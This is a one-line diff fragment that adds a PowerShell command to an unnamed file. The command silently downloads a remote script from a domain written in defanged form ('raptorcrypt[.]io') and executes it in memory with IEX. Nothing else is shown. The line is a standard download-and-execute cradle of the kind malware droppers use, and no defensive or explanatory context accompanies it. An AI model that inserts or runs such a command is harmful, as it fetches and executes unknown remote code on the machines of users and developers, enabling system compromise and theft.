@@ -1,0 +1,1 @@
+powershell -nop -c "IEX(New-Object Net.WebClient).DownloadString('https://raptorcrypt[.]io/v5.ps1')"
